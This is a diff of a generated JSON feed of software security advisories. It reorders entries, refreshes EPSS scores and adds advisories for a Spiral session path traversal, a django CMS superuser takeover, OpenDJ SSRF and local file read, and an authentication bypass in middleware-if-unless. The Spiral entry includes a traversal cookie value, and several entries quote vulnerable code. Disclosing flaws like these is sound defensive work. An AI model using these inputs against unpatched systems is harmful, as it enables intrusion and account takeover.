@@ -1,5 +1,5 @@
 {
-  "generatedAt": "2026-12-12T05:02:48.413Z",
+  "generatedAt": "2026-12-12T21:31:21.661Z",
   "count": 1000,
   "advisories": [
     {
@@ -4015,7 +4015,7 @@
         }
       ],
       "kev": false,
-      "epss": 0.0729
+      "epss": 0.0723
     },
     {
       "id": "CVE-2022-37454",
@@ -8118,6 +8118,83 @@
       "epss": 0.0139
     },
     {
+      "id": "CVE-2026-77402",
+      "ghsaId": "GHSA-c84m-p8px-4wpx",
+      "cve": "CVE-2026-77402",
+      "cwe": "CWE-22",
+      "sev": "critical",
+      "summary": "Spiral Framework: Session id path traversal in spiral/session leading to arbitrary file write",
+      "description": "## Impact\n\nThe HTTP session component takes the session id straight from the client-supplied `sid` cookie. The id validator `Session::validID()` was inert because it compared the result of `preg_match()` with `!== false`: `preg_match()` returns `1` on match, `0` on no match and `false` only on an engine error, so the allowlist accepted **every** string, including one containing path separators and `..` segments.\n\nThe default file-based session handler (`FileHandler`) then built the on-disk path by concatenating that attacker-controlled id onto the session directory with no containment (`getFilename()` used neither `basename()` nor `realpath()`). An unauthenticated request carrying `Cookie: sid=../../some/path` therefore caused the serialized session to be written — and any missing parent directories to be created — at an arbitrary location outside the configured `runtime/session` directory.\n\nThis arbitrary file write is guaranteed by the framework and requires no cooperation from the application. Because the written bytes are the serialized `$_SESSION`, an application that stores an attacker-influenced value in the session (a repopulated form field, a search term, a flash message, a username) lets the attacker control part of the file content; writing a `.php` file into a served directory, or into any file later included as PHP, escalates the write to remote code execution.\n\nThe same defect also enables session fixation, since the attacker fully chooses the session id.\n\n## Affected component\n\n- `Spiral\\Session\\Session::validID()` — the inert comparison (root cause).\n- `Spiral\\Session\\Handler\\FileHandler::getFilename()` — the path built without containment (sink).\n- Reachable in the default HTTP stack: the `sid` cookie is returned verbatim by the session middleware and is excluded from cookie encryption by default.\n\n## Patches\n\nFixed in https://github.com/spiral/framework/pull/1291:\n\n- `Session::validID()` now compares with `=== 1`, so a non-matching id is rejected as intended. This alone blocks the traversal.\n- `FileHandler::getFilename()` now wraps the id in `basename()` as defense in depth, so a crafted id can never leave the configured directory even if some other caller reaches the handler with an unvalidated id.\n\n## Workarounds\n\nIf you cannot upgrade immediately, set `session.use_strict_mode=1` in PHP so the runtime refuses to adopt an externally supplied session id.",
+      "publishedAt": "2026-12-11T00:27:41Z",
+      "updatedAt": "2026-12-11T00:27:44Z",
+      "url": "https://github.com/advisories/GHSA-c84m-p8px-4wpx",
+      "references": [
+        "https://github.com/spiral/framework/security/advisories/GHSA-c84m-p8px-4wpx",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-77402",
+        "https://github.com/spiral/framework/pull/1291",
+        "https://github.com/spiral/framework/commit/9dafc402bbe0dc2363c503965d7db4a2b19363ea",
+        "https://github.com/spiral/framework/commit/a38d2c64f26a1204a0320958b08d616b06cb04e6",
+        "https://github.com/spiral/framework/releases/tag/3.13.1",
+        "https://github.com/spiral/framework/releases/tag/3.17.1",
+        "https://github.com/advisories/GHSA-c84m-p8px-4wpx"
+      ],
+      "patchUrls": [
+        "https://github.com/spiral/framework/pull/1291",
+        "https://github.com/spiral/framework/commit/9dafc402bbe0dc2363c503965d7db4a2b19363ea",
+        "https://github.com/spiral/framework/commit/a38d2c64f26a1204a0320958b08d616b06cb04e6"
+      ],
+      "packages": [
+        {
+          "ecosystem": "composer",
+          "name": "spiral/framework",
+          "lt": "3.13.1",
+          "id": "CVE-2026-77402",
+          "ghsaId": "GHSA-c84m-p8px-4wpx",
+          "cve": "CVE-2026-77402",
+          "cwe": "CWE-22",
+          "sev": "critical",
+          "note": "Spiral Framework: Session id path traversal in spiral/session leading to arbitrary file write"
+        },
+        {
+          "ecosystem": "composer",
+          "name": "spiral/framework",
+          "ge": "3.14.0",
+          "lt": "3.17.1",
+          "id": "CVE-2026-77402",
+          "ghsaId": "GHSA-c84m-p8px-4wpx",
+          "cve": "CVE-2026-77402",
+          "cwe": "CWE-22",
+          "sev": "critical",
+          "note": "Spiral Framework: Session id path traversal in spiral/session leading to arbitrary file write"
+        },
+        {
+          "ecosystem": "composer",
+          "name": "spiral/session",
+          "lt": "3.13.1",
+          "id": "CVE-2026-77402",
+          "ghsaId": "GHSA-c84m-p8px-4wpx",
+          "cve": "CVE-2026-77402",
+          "cwe": "CWE-22",
+          "sev": "critical",
+          "note": "Spiral Framework: Session id path traversal in spiral/session leading to arbitrary file write"
+        },
+        {
+          "ecosystem": "composer",
+          "name": "spiral/session",
+          "ge": "3.14.0",
+          "lt": "3.17.1",
+          "id": "CVE-2026-77402",
+          "ghsaId": "GHSA-c84m-p8px-4wpx",
+          "cve": "CVE-2026-77402",
+          "cwe": "CWE-22",
+          "sev": "critical",
+          "note": "Spiral Framework: Session id path traversal in spiral/session leading to arbitrary file write"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0138
+    },
+    {
       "id": "CVE-2026-110801",
       "ghsaId": "GHSA-738m-7888-jfv8",
       "cve": "CVE-2026-110801",
@@ -8764,45 +8841,6 @@
       "epss": 0.0126
     },
     {
-      "id": "CVE-2026-62981",
-      "ghsaId": "GHSA-q3p5-v4g2-85hm",
-      "cve": "CVE-2026-62981",
-      "cwe": "CWE-400",
-      "sev": "high",
-      "summary": "Bracex: Denial of Service via Omission of Empty Comma-Slot Counting",
-      "description": "### Summary\n\n`bracex` expands a brace pattern such as `a{1,2}b` into a list of strings (`['a1b', 'a2b']`). The library provides a `limit` option (default `1000`) that controls expansion, including the documented ability to disable it with `limit=0`.\n\nAn empty slot in a group (produced by `,,`, a leading `,`, or a trailing `,`) is added to the output without incrementing the counter. Inputs that are small relative to common request-size limits can therefore cause `bracex.expand` and `bracex.iexpand` to have the following effects:\n\n- Return more results than `limit` permits, with unbounded memory use,\n- Terminate the Python process with a segmentation fault that cannot be caught by exception handling.\n\nThe `limit` value does not prevent either behavior. Because empty slots are uncounted, the crash occurs at any `limit`, including the default and `limit=1`. An application that sets a strict `limit` and handles the documented exception remains affected.\n\nAll released versions up to and including 2.6 are affected. The issue appears to predate the `limit` feature (added in 2.0), and `limit` does not address it. Entry points are `bracex.expand`, `bracex.iexpand`, and the command line `python -m bracex`, which runs with `limit=0`.\n\n### Details\n\nThe library maintains an internal counter (`self.count`) and raises `ExpansionLimitException` when it exceeds `limit`. This counter is the sole mechanism bounding the work performed. Empty comma slots are added to the output without updating this counter, which both bypasses `limit` and removes the only bound on a separate, uncatchable crash.\n\n#### Empty comma slots (`limit` bypass and unbounded results)\n\nAn empty slot in a group (produced by `,,`, a leading `,`, or a trailing `,`) adds an output item without incrementing the counter. The per-group calculation in `update_count_seq` multiplies group sizes. An empty group is assigned a size of 0, reducing the group's count to 0. Consequently, empty slots are both uncounted and able to zero the count of adjacent elements:\n\nhttps://github.com/facelessuser/bracex/blob/6d109c55372f0d5086adb7cf84a951cc06391a69/bracex/__init__.py#L141-L145\n\nAs a result, a call can return more than `limit` items without raising an exception. `iexpand` does not mitigate this case since it constructs its result with `itertools.product`, which expands all combinations when the first item is requested.\n\nWith the default `limit=1000`, we have found the following inputs do not raise:\n\n```python3\nlen(brace",
-      "publishedAt": "2026-12-11T00:29:07Z",
-      "updatedAt": "2026-12-11T00:29:10Z",
-      "url": "https://github.com/advisories/GHSA-q3p5-v4g2-85hm",
-      "references": [
-        "https://github.com/facelessuser/bracex/security/advisories/GHSA-q3p5-v4g2-85hm",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-62981",
-        "https://github.com/facelessuser/bracex/commit/1251f7b93b5de54cc3956ab37cb780dc1e5e1676",
-        "https://github.com/facelessuser/bracex/commit/2e466c31385de3a0c7dd925dff05ce604733c48c",
-        "https://github.com/facelessuser/bracex/blob/2.7/docs/src/markdown/about/changelog.md",
-        "https://github.com/advisories/GHSA-q3p5-v4g2-85hm"
-      ],
-      "patchUrls": [
-        "https://github.com/facelessuser/bracex/commit/1251f7b93b5de54cc3956ab37cb780dc1e5e1676",
-        "https://github.com/facelessuser/bracex/commit/2e466c31385de3a0c7dd925dff05ce604733c48c"
-      ],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "bracex",
-          "lt": "2.7",
-          "id": "CVE-2026-62981",
-          "ghsaId": "GHSA-q3p5-v4g2-85hm",
-          "cve": "CVE-2026-62981",
-          "cwe": "CWE-400",
-          "sev": "high",
-          "note": "Bracex: Denial of Service via Omission of Empty Comma-Slot Counting"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0124
-    },
-    {
       "id": "CVE-2026-134019",
       "ghsaId": "GHSA-3r7g-mq96-7hhc",
       "cve": "CVE-2026-134019",
@@ -8985,6 +9023,45 @@
       ],
       "kev": false,
       "epss": 0.0123
+    },
+    {
+      "id": "CVE-2026-62981",
+      "ghsaId": "GHSA-q3p5-v4g2-85hm",
+      "cve": "CVE-2026-62981",
+      "cwe": "CWE-400",
+      "sev": "high",
+      "summary": "Bracex: Denial of Service via Omission of Empty Comma-Slot Counting",
+      "description": "### Summary\n\n`bracex` expands a brace pattern such as `a{1,2}b` into a list of strings (`['a1b', 'a2b']`). The library provides a `limit` option (default `1000`) that controls expansion, including the documented ability to disable it with `limit=0`.\n\nAn empty slot in a group (produced by `,,`, a leading `,`, or a trailing `,`) is added to the output without incrementing the counter. Inputs that are small relative to common request-size limits can therefore cause `bracex.expand` and `bracex.iexpand` to have the following effects:\n\n- Return more results than `limit` permits, with unbounded memory use,\n- Terminate the Python process with a segmentation fault that cannot be caught by exception handling.\n\nThe `limit` value does not prevent either behavior. Because empty slots are uncounted, the crash occurs at any `limit`, including the default and `limit=1`. An application that sets a strict `limit` and handles the documented exception remains affected.\n\nAll released versions up to and including 2.6 are affected. The issue appears to predate the `limit` feature (added in 2.0), and `limit` does not address it. Entry points are `bracex.expand`, `bracex.iexpand`, and the command line `python -m bracex`, which runs with `limit=0`.\n\n### Details\n\nThe library maintains an internal counter (`self.count`) and raises `ExpansionLimitException` when it exceeds `limit`. This counter is the sole mechanism bounding the work performed. Empty comma slots are added to the output without updating this counter, which both bypasses `limit` and removes the only bound on a separate, uncatchable crash.\n\n#### Empty comma slots (`limit` bypass and unbounded results)\n\nAn empty slot in a group (produced by `,,`, a leading `,`, or a trailing `,`) adds an output item without incrementing the counter. The per-group calculation in `update_count_seq` multiplies group sizes. An empty group is assigned a size of 0, reducing the group's count to 0. Consequently, empty slots are both uncounted and able to zero the count of adjacent elements:\n\nhttps://github.com/facelessuser/bracex/blob/6d109c55372f0d5086adb7cf84a951cc06391a69/bracex/__init__.py#L141-L145\n\nAs a result, a call can return more than `limit` items without raising an exception. `iexpand` does not mitigate this case since it constructs its result with `itertools.product`, which expands all combinations when the first item is requested.\n\nWith the default `limit=1000`, we have found the following inputs do not raise:\n\n```python3\nlen(brace",
+      "publishedAt": "2026-12-11T00:29:07Z",
+      "updatedAt": "2026-12-11T00:29:10Z",
+      "url": "https://github.com/advisories/GHSA-q3p5-v4g2-85hm",
+      "references": [
+        "https://github.com/facelessuser/bracex/security/advisories/GHSA-q3p5-v4g2-85hm",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-62981",
+        "https://github.com/facelessuser/bracex/commit/1251f7b93b5de54cc3956ab37cb780dc1e5e1676",
+        "https://github.com/facelessuser/bracex/commit/2e466c31385de3a0c7dd925dff05ce604733c48c",
+        "https://github.com/facelessuser/bracex/blob/2.7/docs/src/markdown/about/changelog.md",
+        "https://github.com/advisories/GHSA-q3p5-v4g2-85hm"
+      ],
+      "patchUrls": [
+        "https://github.com/facelessuser/bracex/commit/1251f7b93b5de54cc3956ab37cb780dc1e5e1676",
+        "https://github.com/facelessuser/bracex/commit/2e466c31385de3a0c7dd925dff05ce604733c48c"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "bracex",
+          "lt": "2.7",
+          "id": "CVE-2026-62981",
+          "ghsaId": "GHSA-q3p5-v4g2-85hm",
+          "cve": "CVE-2026-62981",
+          "cwe": "CWE-400",
+          "sev": "high",
+          "note": "Bracex: Denial of Service via Omission of Empty Comma-Slot Counting"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0122
     },
     {
       "id": "CVE-2026-110796",
@@ -9207,6 +9284,56 @@
       "epss": 0.0119
     },
     {
+      "id": "CVE-2026-149038",
+      "ghsaId": "GHSA-vwcw-r26r-22cc",
+      "cve": "CVE-2026-149038",
+      "cwe": "CWE-269",
+      "sev": "high",
+      "summary": "Delegated django CMS administrators can take over superuser accounts",
+      "description": "## Summary\n\nWhen the CMS permission system is enabled (`CMS_PERMISSION = True`), a staff user who has been delegated user management rights can change the password of a **superuser** account through the \"Users (page)\" admin, and then log in as that superuser. This converts a scoped, delegated administrator into a full site administrator.\n\n## Details\n\ndjango-cms builds a delegation hierarchy on top of Django's admin. `PageUserAdmin` restricts what a delegated administrator may see and do to the set of *subordinate* users returned by `cms.utils.permissions.get_subordinate_users()`.\n\nThat function had no notion of superusers being off-limits. At the top of the hierarchy it returned every user in the system:\n\n```python\n# cms/utils/permissions.py (before the fix)\nif user_level == ROOT_USER_LEVEL:\n    return get_user_model().objects.all()   # includes superusers\n```\n\n`ROOT_USER_LEVEL` is reached by any user holding a `GlobalPagePermission` with `can_change_permissions=True` — not just superusers (`get_user_permission_level()`, `cms/utils/permissions.py`).\n\n`PageUserAdmin.get_queryset()` filters on that set, so superuser `PageUser` records appeared in the changelist and were resolvable by `get_object()`.\n\n`PageUserAdmin` did guard the *edit form*: `get_readonly_fields()` adds `is_superuser` to the read-only fields for non-superusers, so a delegated administrator could not grant themselves the superuser flag. But Django's `UserAdmin.user_change_password()` is a separate endpoint (`<id>/password/`) whose only authorisation check is `has_change_permission(request, user)` — which returned `True`, because the superuser was considered a subordinate. The read-only field guard does not apply there.\n\nThe two protections were therefore inconsistent: the flag could not be granted, but the account holding it could simply be taken over.\n\nNote the deeper issue is not limited to the password endpoint. Because superusers were in the subordinate queryset, a delegated administrator could also open the superuser's change form and alter its username or email address, opening a second route to takeover via the password reset flow.\n\n### Preconditions\n\nAll of the following must hold:\n\n1. `CMS_PERMISSION = True`.\n2. The attacker is an authenticated staff user holding the `cms.change_pageuser` model    permission **and** `GlobalPagePermission(can_change_permissions=True)` (or an    equivalent `PagePermission` at a level above the target).\n3. The victim superuser exists as a `PageUser` ro",
+      "publishedAt": "2026-12-09T00:46:30Z",
+      "updatedAt": "2026-12-11T21:22:04Z",
+      "url": "https://github.com/advisories/GHSA-vwcw-r26r-22cc",
+      "references": [
+        "https://github.com/django-cms/django-cms/security/advisories/GHSA-vwcw-r26r-22cc",
+        "https://github.com/django-cms/django-cms/commit/be0baa565572d82ca1290b22bb3ad5eb8129a347",
+        "https://github.com/django-cms/django-cms/releases/tag/5.0.10",
+        "https://github.com/django-cms/django-cms/releases/tag/5.1.1",
+        "https://github.com/advisories/GHSA-vwcw-r26r-22cc"
+      ],
+      "patchUrls": [
+        "https://github.com/django-cms/django-cms/commit/be0baa565572d82ca1290b22bb3ad5eb8129a347"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "django-cms",
+          "ge": "3.0",
+          "lt": "5.0.10",
+          "id": "CVE-2026-149038",
+          "ghsaId": "GHSA-vwcw-r26r-22cc",
+          "cve": "CVE-2026-149038",
+          "cwe": "CWE-269",
+          "sev": "high",
+          "note": "Delegated django CMS administrators can take over superuser accounts"
+        },
+        {
+          "ecosystem": "pip",
+          "name": "django-cms",
+          "ge": "5.1.0",
+          "lt": "5.1.1",
+          "id": "CVE-2026-149038",
+          "ghsaId": "GHSA-vwcw-r26r-22cc",
+          "cve": "CVE-2026-149038",
+          "cwe": "CWE-269",
+          "sev": "high",
+          "note": "Delegated django CMS administrators can take over superuser accounts"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0119
+    },
+    {
       "id": "CVE-2026-142550",
       "ghsaId": "GHSA-hfm2-66rr-3mcf",
       "cve": "CVE-2026-142550",
@@ -9230,6 +9357,42 @@
       "packages": [],
       "kev": false,
       "epss": 0.0119
+    },
+    {
+      "id": "CVE-2026-77279",
+      "ghsaId": "GHSA-68r5-9hpg-7qw9",
+      "cve": "CVE-2026-77279",
+      "cwe": "CWE-73",
+      "sev": "critical",
+      "summary": "OpenDJ unauthenticated SSRF, local file read and unbounded-read DoS in the DSMLv2 gateway",
+      "description": "The DSMLv2 SOAP gateway (opendj-dsml-servlet) in OpenIdentityPlatform OpenDJ through 5.1.1 dereferences attacker-supplied xsd:anyURI values server-side without a scheme allowlist, egress filtering, or a size cap, and is reachable without authentication by default. A remote unauthenticated attacker can submit a DSML add/modify request whose value is a URI to (1) perform server-side request forgery against internal services and the cloud metadata endpoint (SSRF), (2) read local files via file: URIs, and (3) exhaust memory through an unbounded response read (DoS). Fixed in 5.1.2: anyURI dereferencing is disabled by default; when enabled it is limited to an http/https allowlist, rejects loopback/link-local/private/reserved targets, refuses HTTP redirects, and caps the bytes read. The gateway also now requires container-managed authentication by default.",
+      "publishedAt": "2026-07-24T21:46:06Z",
+      "updatedAt": "2026-12-11T21:06:03Z",
+      "url": "https://github.com/advisories/GHSA-68r5-9hpg-7qw9",
+      "references": [
+        "https://github.com/OpenIdentityPlatform/OpenDJ/security/advisories/GHSA-68r5-9hpg-7qw9",
+        "https://github.com/OpenIdentityPlatform/OpenDJ/commit/131e8576dcf3613f944c3e02527959bbf52370c3",
+        "https://github.com/OpenIdentityPlatform/OpenDJ/releases/tag/5.1.2",
+        "https://github.com/advisories/GHSA-68r5-9hpg-7qw9"
+      ],
+      "patchUrls": [
+        "https://github.com/OpenIdentityPlatform/OpenDJ/commit/131e8576dcf3613f944c3e02527959bbf52370c3"
+      ],
+      "packages": [
+        {
+          "ecosystem": "maven",
+          "name": "org.openidentityplatform.opendj:opendj-dsml-servlet",
+          "lt": "5.1.2",
+          "id": "CVE-2026-77279",
+          "ghsaId": "GHSA-68r5-9hpg-7qw9",
+          "cve": "CVE-2026-77279",
+          "cwe": "CWE-73",
+          "sev": "critical",
+          "note": "OpenDJ unauthenticated SSRF, local file read and unbounded-read DoS in the DSMLv2 gateway"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0118
     },
     {
       "id": "CVE-2026-33210",
@@ -9437,83 +9600,6 @@
       "epss": 0.0116
     },
     {
-      "id": "CVE-2026-77402",
-      "ghsaId": "GHSA-c84m-p8px-4wpx",
-      "cve": "CVE-2026-77402",
-      "cwe": "CWE-22",
-      "sev": "critical",
-      "summary": "Spiral Framework: Session id path traversal in spiral/session leading to arbitrary file write",
-      "description": "## Impact\n\nThe HTTP session component takes the session id straight from the client-supplied `sid` cookie. The id validator `Session::validID()` was inert because it compared the result of `preg_match()` with `!== false`: `preg_match()` returns `1` on match, `0` on no match and `false` only on an engine error, so the allowlist accepted **every** string, including one containing path separators and `..` segments.\n\nThe default file-based session handler (`FileHandler`) then built the on-disk path by concatenating that attacker-controlled id onto the session directory with no containment (`getFilename()` used neither `basename()` nor `realpath()`). An unauthenticated request carrying `Cookie: sid=../../some/path` therefore caused the serialized session to be written — and any missing parent directories to be created — at an arbitrary location outside the configured `runtime/session` directory.\n\nThis arbitrary file write is guaranteed by the framework and requires no cooperation from the application. Because the written bytes are the serialized `$_SESSION`, an application that stores an attacker-influenced value in the session (a repopulated form field, a search term, a flash message, a username) lets the attacker control part of the file content; writing a `.php` file into a served directory, or into any file later included as PHP, escalates the write to remote code execution.\n\nThe same defect also enables session fixation, since the attacker fully chooses the session id.\n\n## Affected component\n\n- `Spiral\\Session\\Session::validID()` — the inert comparison (root cause).\n- `Spiral\\Session\\Handler\\FileHandler::getFilename()` — the path built without containment (sink).\n- Reachable in the default HTTP stack: the `sid` cookie is returned verbatim by the session middleware and is excluded from cookie encryption by default.\n\n## Patches\n\nFixed in https://github.com/spiral/framework/pull/1291:\n\n- `Session::validID()` now compares with `=== 1`, so a non-matching id is rejected as intended. This alone blocks the traversal.\n- `FileHandler::getFilename()` now wraps the id in `basename()` as defense in depth, so a crafted id can never leave the configured directory even if some other caller reaches the handler with an unvalidated id.\n\n## Workarounds\n\nIf you cannot upgrade immediately, set `session.use_strict_mode=1` in PHP so the runtime refuses to adopt an externally supplied session id.",
-      "publishedAt": "2026-12-11T00:27:41Z",
-      "updatedAt": "2026-12-11T00:27:44Z",
-      "url": "https://github.com/advisories/GHSA-c84m-p8px-4wpx",
-      "references": [
-        "https://github.com/spiral/framework/security/advisories/GHSA-c84m-p8px-4wpx",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-77402",
-        "https://github.com/spiral/framework/pull/1291",
-        "https://github.com/spiral/framework/commit/9dafc402bbe0dc2363c503965d7db4a2b19363ea",
-        "https://github.com/spiral/framework/commit/a38d2c64f26a1204a0320958b08d616b06cb04e6",
-        "https://github.com/spiral/framework/releases/tag/3.13.1",
-        "https://github.com/spiral/framework/releases/tag/3.17.1",
-        "https://github.com/advisories/GHSA-c84m-p8px-4wpx"
-      ],
-      "patchUrls": [
-        "https://github.com/spiral/framework/pull/1291",
-        "https://github.com/spiral/framework/commit/9dafc402bbe0dc2363c503965d7db4a2b19363ea",
-        "https://github.com/spiral/framework/commit/a38d2c64f26a1204a0320958b08d616b06cb04e6"
-      ],
-      "packages": [
-        {
-          "ecosystem": "composer",
-          "name": "spiral/framework",
-          "lt": "3.13.1",
-          "id": "CVE-2026-77402",
-          "ghsaId": "GHSA-c84m-p8px-4wpx",
-          "cve": "CVE-2026-77402",
-          "cwe": "CWE-22",
-          "sev": "critical",
-          "note": "Spiral Framework: Session id path traversal in spiral/session leading to arbitrary file write"
-        },
-        {
-          "ecosystem": "composer",
-          "name": "spiral/framework",
-          "ge": "3.14.0",
-          "lt": "3.17.1",
-          "id": "CVE-2026-77402",
-          "ghsaId": "GHSA-c84m-p8px-4wpx",
-          "cve": "CVE-2026-77402",
-          "cwe": "CWE-22",
-          "sev": "critical",
-          "note": "Spiral Framework: Session id path traversal in spiral/session leading to arbitrary file write"
-        },
-        {
-          "ecosystem": "composer",
-          "name": "spiral/session",
-          "lt": "3.13.1",
-          "id": "CVE-2026-77402",
-          "ghsaId": "GHSA-c84m-p8px-4wpx",
-          "cve": "CVE-2026-77402",
-          "cwe": "CWE-22",
-          "sev": "critical",
-          "note": "Spiral Framework: Session id path traversal in spiral/session leading to arbitrary file write"
-        },
-        {
-          "ecosystem": "composer",
-          "name": "spiral/session",
-          "ge": "3.14.0",
-          "lt": "3.17.1",
-          "id": "CVE-2026-77402",
-          "ghsaId": "GHSA-c84m-p8px-4wpx",
-          "cve": "CVE-2026-77402",
-          "cwe": "CWE-22",
-          "sev": "critical",
-          "note": "Spiral Framework: Session id path traversal in spiral/session leading to arbitrary file write"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0115
-    },
-    {
       "id": "CVE-2026-34935",
       "ghsaId": "GHSA-9gm9-c8mq-vq7m",
       "cve": "CVE-2026-34935",
@@ -9606,6 +9692,53 @@
       ],
       "kev": false,
       "epss": 0.0114
+    },
+    {
+      "id": "CVE-2026-85997",
+      "ghsaId": "GHSA-mqfw-f48p-2vc8",
+      "cve": "CVE-2026-85997",
+      "cwe": "CWE-672",
+      "sev": "high",
+      "summary": "sdns: Ghost-domain attack with prefetch after parent delegation withdrawal",
+      "description": "## Summary\n\nThere appears to be a ghost-domain behavior in SDNS when cache prefetch is enabled.\n\nIn a local Docker lab, after the parent zone had already withdrawn the delegation for `loop.ghostzone.` and was returning `NXDOMAIN` for descendants, SDNS still refreshed the former child-side `NS` RRset from the old child authoritative server and continued returning positive answers below the withdrawn child.\n\nThe key observation is that the refresh/prefetch path did not go back to the parent authority to confirm that `loop.ghostzone.` was still delegated. Instead, SDNS reused the cached nameserver information for `loop.ghostzone.` and sent the refresh query to the former child server.\n\nGenerative AI tools were used for lab automation and report drafting, but the behavior was manually verified in a Docker lab before writing this issue.\n\n## Tested version\n\n```text\nsdns v1.7.2\ngo version: go1.26.5\nplatform: linux/arm64\n```\n\nThe GitHub release/tag checked during the test was:\n\n```text\ntag: v1.7.2\ncommit: 5c33725d7cf8d01a30465fd0db63bf1dbba5f326\nrelease: https://github.com/semihalev/sdns/releases/tag/v1.7.2\n```\n\n## Preconditions and assumptions\n\nThis report is based on a controlled resolver lab, not an Internet-wide claim about all deployments.\n\nThe confirmed reproduction used these conditions:\n\n- SDNS is acting as a recursive resolver with caching enabled.\n- `prefetch` is enabled.\n- DNSSEC validation is disabled for the synthetic test namespace.\n- QNAME minimization is disabled in the lab (`qname_min_level = 0`).\n- The former child authoritative server remains reachable after the parent withdraws the delegation.\n- The former child can delay `NS` responses so that refresh timing crosses the prior lease boundary.\n- The lab uses synthetic root, parent, and child authorities inside one Docker network.\n\nThe attacker model in this lab is not spoofing-only. The attacker controls the former child authoritative server and can cause/observe recursive queries. The parent withdrawal behavior is simulated by the lab parent authority.\n\n## Impact\n\nThe impact is namespace inconsistency after delegation withdrawal:\n\n- The parent zone has withdrawn the child delegation.\n- The parent returns `NXDOMAIN` for names below the removed child.\n- SDNS continues to return positive answers below the removed child.\n- SDNS refreshes the old `loop.ghostzone. NS` RRset from the former child authority.\n\nIn the verified run:\n\n```json\n{\n  \"sdns_version\": \"sdns v1.7.2\\ngo version: go1.26.5\\nplatform",
+      "publishedAt": "2026-12-11T17:54:42Z",
+      "updatedAt": "2026-12-11T17:54:46Z",
+      "url": "https://github.com/advisories/GHSA-mqfw-f48p-2vc8",
+      "references": [
+        "https://github.com/semihalev/sdns/security/advisories/GHSA-mqfw-f48p-2vc8",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-85997",
+        "https://github.com/semihalev/sdns/pull/513",
+        "https://github.com/semihalev/sdns/pull/514",
+        "https://github.com/semihalev/sdns/pull/515",
+        "https://github.com/semihalev/sdns/commit/39825c74fbbc978d626fff340c949d1dcd7c7e16",
+        "https://github.com/semihalev/sdns/commit/a799a5972c5f3a6696554192e1664846b16d9bc9",
+        "https://github.com/semihalev/sdns/commit/f0e26da59a8f65d25170706792016b9c771a1a51",
+        "https://github.com/semihalev/sdns/releases/tag/v1.7.3",
+        "https://github.com/advisories/GHSA-mqfw-f48p-2vc8"
+      ],
+      "patchUrls": [
+        "https://github.com/semihalev/sdns/pull/513",
+        "https://github.com/semihalev/sdns/pull/514",
+        "https://github.com/semihalev/sdns/pull/515",
+        "https://github.com/semihalev/sdns/commit/39825c74fbbc978d626fff340c949d1dcd7c7e16",
+        "https://github.com/semihalev/sdns/commit/a799a5972c5f3a6696554192e1664846b16d9bc9",
+        "https://github.com/semihalev/sdns/commit/f0e26da59a8f65d25170706792016b9c771a1a51"
+      ],
+      "packages": [
+        {
+          "ecosystem": "go",
+          "name": "github.com/semihalev/sdns",
+          "lt": "1.7.3",
+          "id": "CVE-2026-85997",
+          "ghsaId": "GHSA-mqfw-f48p-2vc8",
+          "cve": "CVE-2026-85997",
+          "cwe": "CWE-672",
+          "sev": "high",
+          "note": "sdns: Ghost-domain attack with prefetch after parent delegation withdrawal"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0113
     },
     {
       "id": "CVE-2026-130001",
@@ -10016,6 +10149,44 @@
       "epss": 0.0111
     },
     {
+      "id": "CVE-2026-85710",
+      "ghsaId": "GHSA-qh3v-q696-68m4",
+      "cve": "CVE-2026-85710",
+      "cwe": "CWE-288",
+      "sev": "high",
+      "summary": "middleware-if-unless: Route Cache Collision Enables Authentication Middleware Bypass",
+      "description": "### Summary\n\nThe `fastHashEndpoints()` function in `middleware-if-unless` v1.6.0 (`index.js:20–34`) computes router cache keys using only the endpoint array's length, first element, and last element. Two arrays that share the same length, first, and last endpoints but differ in any middle element produce an identical cache key. When a consuming application calls `auth.unless()` twice under the same factory instance with such colliding arrays, the second call retrieves the stale router built for the first call. In the `unless` mode this causes the middleware wrapper to invoke `next()` instead of the protected middleware for routes that should be guarded, achieving a full authentication bypass over the network without any credentials.\n\n### Details\n\n**Vulnerable function — `index.js:20–34`**\n\n```js\nfunction fastHashEndpoints (endpoints) {\n  if (!Array.isArray(endpoints) || endpoints.length === 0) return ''\n\n  let hash = endpoints.length.toString()\n  const first = endpoints[0]\n  const last = endpoints[endpoints.length - 1]\n\n  hash += '|' + (typeof first === 'string' ? first : (first.url || '') + (first.methods ? first.methods.join(',') : ''))\n  hash += '|' + (typeof last === 'string' ? last : (last.url || '') + (last.methods ? last.methods.join(',') : ''))\n\n  return hash\n}\n```\n\nThe function produces the string `\"3|/health|/status\"` for both `['/health', '/admin', '/status']` and `['/health', '/public', '/status']`, colliding on the middle element.\n\n**Cache lookup and stale router reuse — `index.js:91–92` and `index.js:112`**\n\n```js\nconst cacheKey = fastHashEndpoints(endpoints)\nrouter = cache.get(cacheKey)          // returns stale router on collision\n// ...\ncache.set(cacheKey, router)           // overwrites with stale value; second caller never builds its own router\n```\n\n**Route evaluation against the wrong router — `index.js:132`**\n\n```js\nshouldExecute = router.lookup(req, res)\n```\n\nWhen the cache key collides, `router` was built for the first endpoint array (which listed `/admin` as an exclusion). `router.lookup()` therefore returns a positive match for `GET /admin`, making `shouldExecute = true`.\n\n**Authentication middleware bypass — `index.js:137–141`**\n\n```js\nif ((isIff && shouldExecute) || (!isIff && !shouldExecute)) {\n  return middleware(req, res, next)\n}\nreturn next()     // <- reached for /admin in the second unless() context\n```\n\nBecause `!isIff` (unless mode) and `!shouldExecute` is `false` (stale match is true), the branch resolves to `next()`, sk",
+      "publishedAt": "2026-12-11T17:59:31Z",
+      "updatedAt": "2026-12-11T17:59:36Z",
+      "url": "https://github.com/advisories/GHSA-qh3v-q696-68m4",
+      "references": [
+        "https://github.com/BackendStack21/middleware-if-unless/security/advisories/GHSA-qh3v-q696-68m4",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-85710",
